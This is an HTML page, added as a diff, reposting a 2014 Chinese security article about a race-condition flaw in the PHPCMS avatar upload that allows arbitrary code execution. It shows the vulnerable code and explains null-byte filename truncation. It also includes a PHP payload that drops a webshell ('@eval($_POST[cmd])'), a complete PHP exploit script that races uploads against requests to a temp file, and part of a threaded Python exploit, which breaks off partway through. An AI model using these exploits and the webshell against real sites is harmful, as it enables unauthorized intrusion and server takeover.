@@ -1,0 +1,502 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHPCMS前台设计缺陷导致任意代码执行【思路详情】</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHPCMS前台设计缺陷导致任意代码执行【思路详情】</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2014-04-25 17:56:36
+
+<br>
+
+浏览：8980
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHPCMS前台设计缺陷导致任意代码执行【思路详情】</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-04-25 17:56:36</span>
+<span class="meta_comments"><a href="articles-26554.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">8980</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">作者在t00ls发过，地址是：<a href="https://www.t00ls.com/thread-25658-1-1.html" target="_blank">https://www.t00ls.com/thread-25658-1-1.html</a>，但是只是Exp；<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2014-049794" target="_blank">乌云</a>这有个完整版，转来给大家看看。<br>
+<strong><font color="Red"><br>
+我们要学习的不仅是技术，还有思路。</font></strong><br>
+<br>
+<div class="quote"><blockquote>利用这个设计缺陷可导致任意代码/命令执行,当然可Getshell.<br>
+<br>
+但PHPCMS代码执行不是这篇文章的主题,今天的主题是：<br>
+主题一：给大家介绍一种通用的设计缺陷,希望能引起各个厂商重视,以及由此衍生出来的一种比较新颖的漏洞利用方法,此设计缺陷目前我已在多个CMS上证明.<br>
+主题二：我想说的是当我们有任何奇思妙想的时候，哪怕这个想法"不切实际"、"不可能"，只要我们想方设法去实践,就会有意想不到的效果,这个漏洞就是证明.</blockquote></div><br>
+
+<br>
+<strong>#1 前言</strong><br>
+<br>
+猛兽来了,我们应该将其绝杀在门外,但是有些人非得把它放进屋内,才杀之,你们难道不知道猛兽的嘴里可能叼了一个炸药包吗? 砰!!!结果全都完完了…<br>
+<br>
+<strong>#2 叼着炸药包的猛兽来了</strong><br>
+<br>
+请先看下面这段代码<div id="code0"><pre><code class="php">&lt;?php<br>
+ if(isset($_GET['src'])){<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; copy($_GET['src'],$_GET['dst']);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; //...<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; unlink($_GET['dst']);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; //...<br>
+ }<br>
+?&gt;</code></pre></div>这段代码实际意义不大,不过,没关系我们重在研究嘛,一种典型的”将猛兽放进室内,才杀之”的案例，我们来看看<div id="code7"><pre><code>猛兽放进室内：copy($_GET['src'],$_GET['dst']);</code></pre></div><div id="code8"><pre><code>这条猛兽不安全,杀之：unlink($_GET['dst']);</code></pre></div><div id="code9"><pre><code>炸药包：$_GET['dst']--&gt;此炸药包非彼炸药包,此炸药包的作用是生成恶意文件 :-)</code></pre></div>上述代码即存在本文所讲的设计缺陷<div id="code10"><pre><code>copy($_GET['src'],$_GET['dst']);</code></pre></div>可将任意文件copy成恶意文件,如木马，后来发现这个文件不安全，后面的unlink($_GET['dst']);将之删除...<br>
+<br>
+但是，各位厂商们 你们可曾想到这个木马可能在你们删除之前,生成了新的木马文件,结果可想而知,SO... 还请在设计产品时多考虑考虑....<br>
+<br>
+<strong>#3 PHPCMS案例</strong><br>
+<br>
+PHPCMS相应的设计缺陷在上传头像的功能处，我们来看看其代码<br>
+<br>
+/phpsso_server/phpcms/modules/phpsso/index.php 第572行开始 uploadavatar()函数<div id="code1"><pre><code class="php">public function uploadavatar() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //根据用户id创建文件夹<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(isset($this-&gt;data['uid']) &amp;&amp; isset($this-&gt;data['avatardata'])) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;uid = $this-&gt;data['uid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;avatardata = $this-&gt;data['avatardata'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit('0');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $dir1 = ceil($this-&gt;uid / 10000);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $dir2 = ceil($this-&gt;uid % 10000 / 1000);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //创建图片存储文件夹<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $avatarfile = pc_base::load_config('system', 'upload_path').'avatar/';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $dir = $avatarfile.$dir1.'/'.$dir2.'/'.$this-&gt;uid.'/';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!file_exists($dir)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; mkdir($dir, 0777, true);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //存储flashpost图片<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $filename = $dir.$this-&gt;uid.'.zip';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; file_put_contents($filename, $this-&gt;avatardata);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; pc_base::load_sys_func('dir');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //解压缩文件<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; pc_base::load_app_class('pclzip', 'phpsso', 0);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $archive = new PclZip($filename);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $archive-&gt;allow_ext = array('jpg');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $list = $archive-&gt;extract(PCLZIP_OPT_PATH, $dir,PCLZIP_OPT_REMOVE_ALL_PATH);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //判断文件安全，删除压缩包和非jpg图片<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $avatararr = array('180x180.jpg', '30x30.jpg', '45x45.jpg', '90x90.jpg');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $files = glob($dir."*");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach($files as $_files) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(is_dir($_files)) dir_delete($_files);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!in_array(basename($_files), $avatararr)) @unlink($_files);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($handle = opendir($dir)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while(false !== ($file = readdir($handle))) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($file !== '.' &amp;&amp; $file !== '..') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!in_array($file, $avatararr)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @unlink($dir.$file);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $info = @getimagesize($dir.$file);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!$info || $info[2] !=2) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @unlink($dir.$file);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;closedir($handle);&nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;db-&gt;update(array('avatar'=&gt;1), array('uid'=&gt;$this-&gt;uid));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit('1');<br>
+}</code></pre></div>大概意思是解压ZIP文件,再删除非jpg文件，目录等(看见了吧,产生了#2所述的设计缺陷,典型的引狼入室,再杀之的设计理念),但由于在此处出现过上传漏洞,增加了这么一行代码：<div id="code2"><pre><code class="php">$archive-&gt;allow_ext = array('jpg');</code></pre></div>只允许jpg格式文件,不允许php后缀的文件,这为我们下面的漏洞利用带来了不少的麻烦,但别急,后面我会讲到突破的方法...<br>
+<br>
+<strong>#4 突破限制产生php临时文件</strong><br>
+<br>
+虽然代码限制了只能是jpg格式的文件,但我们的文件名可以是1.php.php.jpg 对吧,<br>
+<br>
+想到什么没有呢?对！采用文件名截断...行动吧<br>
+<br>
+（为了方便调试，我们加入如下代码,即在解压zip文件后，删除非jpg文件前中断代码的执行）<div id="code3"><pre><code class="php">$archive = new PclZip($filename);<br>
+exit('zanting....');//我们添加的调试代码<br>
+$archive-&gt;allow_ext = array('jpg');<br>
+$list = $archive-&gt;extract(PCLZIP_OPT_PATH, $dir,PCLZIP_OPT_REMOVE_ALL_PATH);</code></pre></div>结果，成功在目录下生成了1.php文件<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/1404251752645cadf49836364e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404251752645cadf49836364e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/14042517527aa75a41dcba46d6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/14042517527aa75a41dcba46d6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>#5 漏洞利用poc</strong><br>
+<br>
+只要有php文件生成那就好办了，poc构想如下：<br>
+<br>
+正常情况：<br>
+<br>
+上传头像--&gt;生成临时文件(1.php)--&gt;删除非jpg文件<br>
+<br>
+我们想要的情况：<br>
+<br>
+上传头像--&gt;生成临时文件(1.php)--&gt;1.php在上层目录生成shell.php文件--&gt;删除1.php等非jpg文件，留下shell.php文件--&gt;成功<br>
+<br>
+1.php.php.jpg文件的内容为：<div id="code4"><pre><code class="php">&lt;?php fputs(fopen('../../../../shell.php','w'),'&lt;?php @eval($_POST[cmd])?&gt;');?&gt;</code></pre></div>同时用数字填充，大小为1 2M左右，同时打包为ZIP包，如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/140425175307f81e8132a314a2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/140425175307f81e8132a314a2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+当然为了能顺利的利用，手工是不行的,程序的执行多快啊 是吧...<br>
+<br>
+于是我们利用PHP写出POC，打开至少15个CMD窗口跑起来,模仿多线程嘛,哈哈...<br>
+<br>
+我相信不一会就会在上层目录生成我们想要的shell.php文件，POC如下 这里就不演示了...<div id="code5"><pre><code class="php">&lt;?php<br>
+/**<br>
+ * Created by felixk3y<br>
+ * Date: 14-01-10<br>
+ * Name: PHPCMS V9.5.2 Arbitrary File Upload Exploit...<br>
+ * Blog: [url]http://weibo.com/rootsafe[/url]<br>
+ */<br>
+ error_reporting(7);<br>
+ if($argc&lt;2){<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; print "\n\tUsage:exp.php [url]www.vulns.org[/url]\n";<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+ }<br>
+ $num = 0;<br>
+ $loop = 0;<br>
+ $host = $argv[1];<br>
+ $posts = post();<br>
+ $shell = "/phpcms/phpsso_server/uploadfile/shell.php";//生成shell的地址<br>
+ $tmpfile = "/phpcms/phpsso_server/uploadfile/avatar/1/1/1/1.php";//临时的php文件,后面会被删除<br>
+ //先访问临时数据包<br>
+ while(++$loop&lt;6){<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;echo "正在进行第".$loop."轮尝试...\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;while(++$num&lt;11){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;echo "正在进行第".$num."次尝试访问临时文件...\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; _get($host,$tmpfile);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$num = 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;while(++$num&lt;51){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo "正在进行第".$num."次提交ZIP数据包同时试访问临时文件...\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; send_http($host,$posts);//正常提交数据包<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //if($num%2==0){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; _get($host,$tmpfile);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //}<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$num = 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;while(++$num&lt;11){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;echo "正在进行第".$num."次尝试访问临时文件...\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; _get($host,$tmpfile);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$num = 0;<br>
+ }<br>
+ $res = _get($host,$shell);<br>
+ if(preg_match('/200 OK/',$res)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo "---&gt;Success!\n\n";<br>
+ }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo "-------&gt;Failed!\n\n";<br>
+ }<br>
+ function post(){<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$asc = hex2asc("00");//目的是截断1.php.php.jpg为1.php<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$repstr = "php".$asc."php";<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$data = "";<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$fp = fopen('phpcms.zip','r');//phpcms.zip要上传的数据包<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;while(!feof($fp)){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $data .=fgets($fp);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$data = preg_replace('/php\.php/i',$repstr,$data);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;return $data;<br>
+ }<br>
+ function hex2asc($str){//进制间转换<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $str = join('',explode('\x',$str));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $len = strlen($str);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for($i=0;$i&lt;$len;$i+=2) $data.=chr(hexdec(substr($str,$i,2)));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $data;<br>
+}<br>
+ function _get($host,$path){ //http get方法<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $headers&nbsp;&nbsp;= "GET $path HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $headers .= "Host: ".$host."\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $headers .= "Connection: close\r\n\r\n";<br>
+&nbsp; &nbsp; $fp = @fsockopen($host,80);<br>
+&nbsp; &nbsp; fputs($fp, $headers);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $resp = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while (!feof($fp)){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $resp .= fgets($fp, 2048);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; return $resp;<br>
+ }<br>
+ function send_http($host,$post)<br>
+ {<br>
+&nbsp; &nbsp; $data = "POST /phpcms/phpsso_server/index.php?m=phpsso&amp;c=index&amp;a=uploadavatar&amp;auth_data=v=1&amp;appid=1&amp;data=f58eCAZVBQJSVAkJA1sCWQpRAFBQVVEBDlYEAgQRWQUOVx9IRTpURxYMZlJWGgoJfmZiDUZXKm5PcjcTbgBfNgoAW0hwFAFqFC9bemJacg HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; $data .= "Host: [url]www.vulns.org[/url]\r\n";<br>
+&nbsp; &nbsp; $data .= "User-Agent: Googlebot/2.1 (+[url]http://www.google.com/bot.html[/url])\r\n";<br>
+&nbsp; &nbsp; $data .= "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n";<br>
+&nbsp; &nbsp; $data .= "Accept-Language: zh-cn,zh;q=0.8,en-us;q=0.5,en;q=0.3\r\n";<br>
+&nbsp; &nbsp; $data .= "Accept-Encoding: gzip, deflate\r\n";<br>
+&nbsp; &nbsp; $data .= "Connection: keep-alive\r\n";<br>
+&nbsp; &nbsp; $data .= "Content-Length: " . strlen($post) . "\r\n\r\n";<br>
+&nbsp; &nbsp; $data .= $post . "\r\n";<br>
+&nbsp; &nbsp; //echo $data;<br>
+&nbsp; &nbsp; $fp = @fsockopen($host,80,$errno,$errstr,30);<br>
+&nbsp; &nbsp; if(!$fp){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $errno.'--&gt;'.$errstr."\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit('Could not connect to: '.$host);<br>
+&nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fputs($fp, $data);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$back = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while(!feof($fp)){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$back .= fgets($fp, 2048);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fclose($fp);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; return $back;<br>
+ }<br>
+ ?&gt;</code></pre></div><strong>#6 Exp利用代码</strong><br>
+<br>
+为了方便利用，最后我用py写了最终的EXP,代码如下<div id="code6"><pre><code class="python">#coding=GB2312<br>
+#Date: 2014-01-11 23:50<br>
+#Created by felixk3y<br>
+#Name: PHPCMS &lt;=V9.5.2 Arbitrary File Upload Exploit...<br>
+#Blog: [url]http://weibo.com/rootsafe[/url]<br>
+<br>
+import os<br>
+import sys<br>
+import socket<br>
+import urllib<br>
+import urllib2<br>
+import threading<br>
+import msvcrt<br>
+<br>
+# postu: 文件上传post的URL<br>
+# shell: 最终生成shell的URL<br>
+# tmpfile: 文件上传生成的临时文件URL<br>
+# postu &amp; shell &amp; tmpfile 这三个参数根据具体情况更改<br>
+postu&nbsp; &nbsp;= '/install_package/phpsso_server/index.php'<br>
+shell&nbsp; &nbsp;= '/install_package/phpsso_server/uploadfile/shell.php'<br>
+tmpfile = '/install_package/phpsso_server/uploadfile/avatar/1/1/1/1.php'<br>
+<br>
+class upload(threading.Thread):<br>
+&nbsp; &nbsp; def __init__(self,num,loop,host,header,tmpfile,shell):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;threading.Thread.__init__(self)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.num&nbsp; &nbsp;&nbsp;&nbsp;= num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.loop&nbsp; &nbsp; = loop<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.host&nbsp; &nbsp; = host<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.header&nbsp;&nbsp;= header<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.shell&nbsp; &nbsp;= '%s%s' % (host,shell)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.tmpfile = '%s%s' % (host,tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; def run(self):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while True:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print '正在进行第%d轮尝试...\n' % self.loop<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while(self.num&lt;3):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '正在进行第%d次尝试访问临时文件...' % self.num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self._get(self.tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.num += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.num = 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while(self.num&lt;11):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '正在进行第%d次提交ZIP数据包同时试访问临时文件...' % self.num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.send_socket(self.host,self.header)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self._get(self.tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.num += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.num = 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while(self.num&lt;11):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '正在进行第%d次尝试访问临时文件...' % self.num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self._get(self.tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.num += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.loop += 1<br>
